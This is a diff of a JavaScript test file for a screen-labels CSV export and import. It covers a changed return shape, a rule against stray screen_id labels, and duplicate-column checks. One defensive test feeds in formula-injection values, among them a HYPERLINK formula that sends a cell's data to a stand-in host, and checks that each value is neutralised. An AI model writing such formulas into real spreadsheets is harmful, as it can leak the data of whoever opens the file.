@@ -18,7 +18,7 @@ describe('the download', () => {
       screen('scr_2', 'Till\nfront', { note: ' two\r\nlines ', store: '0142' }),
       screen('scr_3', 'Plain', {}),
     ];
-    const csv = labelsCsv(screens);
+    const { text: csv } = labelsCsv(screens);
     expect(csv.split('\r\n')[0]).toBe('screen_id,name,note,region,store');
     const back = read(csv);
     expect(back.columns).toEqual(['screen_id', 'name', 'note', 'region', 'store']);
@@ -31,7 +31,7 @@ describe('the download', () => {
 
   it('writes no cell a spreadsheet would run as a formula, and reads each back as it was (review of #612)', () => {
     const labels = { link: '=HYPERLINK("https://x.test/?"&A1,"open")', sum: '+SUM(1)', at: '@x', minus: '-2+3', quote: "'kept", plain: 'north' };
-    const csv = labelsCsv([screen('scr_1', '=1+1', labels)]);
+    const { text: csv } = labelsCsv([screen('scr_1', '=1+1', labels)]);
     const [header, row] = csv.split('\r\n');
     expect(header).toBe('screen_id,name,at,link,minus,plain,quote,sum');
     expect(row).toBe(`scr_1,'=1+1,'@x,"'=HYPERLINK(""https://x.test/?""&A1,""open"")",'-2+3,north,''kept,'+SUM(1)`);
@@ -40,10 +40,19 @@ describe('the download', () => {
     expect(read("screen_id,note\nscr_1,'tis\n").rows).toEqual([['scr_1', "'tis"]]);
   });
 
+  it('leaves out a screen_id label set before #802, and counts the screens that have one', () => {
+    const screens = [screen('scr_1', 'Shop', { screen_id: '0142', region: 'north' }), screen('scr_2', 'Till', { region: 'south' })];
+    const { text, leftOut } = labelsCsv(screens);
+    expect(leftOut).toBe(1);
+    const back = read(text);
+    expect(back.columns).toEqual(['screen_id', 'name', 'region']);
+    expect(importPlan(back, screens, 'merge')).toEqual({ changes: [], problems: [], skipped: [] });
+  });
+
   it("reads back a large fleet's download: 1,000 screens with 31 keys (review of #612)", () => {
     const keys = Array.from({ length: 31 }, (_, k) => `key-${String(k).padStart(2, '0')}`);
     const screens = Array.from({ length: 1000 }, (_, i) => screen(`scr_${i}`, `Screen ${i}`, Object.fromEntries(keys.map((k) => [k, `v${i}`]))));
-    const back = read(labelsCsv(screens));
+    const back = read(labelsCsv(screens).text);
     expect(back.columns).toHaveLength(33);
     expect(back.rows).toHaveLength(1000);
     expect(importPlan(back, screens, 'replace')).toEqual({ changes: [], problems: [], skipped: [] });
@@ -105,11 +114,16 @@ describe('an import’s plan', () => {
       expect.arrayContaining([
         "Column orientation: a system label, set by the screen's settings.",
         'Column region: two columns are this key once lowercased. Keep one.',
-        'Column id: name, id and status are not labels.',
+        'Column id: name, id, status and screen_id are not labels.',
         expect.stringMatching(/^Column bad key: a label key is 1 to 63 lowercase/),
       ]),
     );
     expect(plan(`screen_id,region\nscr_1,${'x'.repeat(64)}\n`).problems).toEqual(['Row 2, region: a label value is at most 63 characters.']);
+  });
+
+  it('refuses a second screen_id column, whatever its case (#802), and says a refused column once, not its cells too', () => {
+    expect(plan('screen_id,SCREEN_ID,region\nscr_1,scr_1,north\n').problems).toEqual(['Column screen_id: name, id, status and screen_id are not labels.']);
+    expect(plan(`screen_id,sf.x\nscr_1,${'x'.repeat(64)}\nscr_2,a\n`).problems).toEqual(['Column sf.x: keys starting sf. are reserved.']);
   });
 
   it('needs a column that finds the screen', () => {
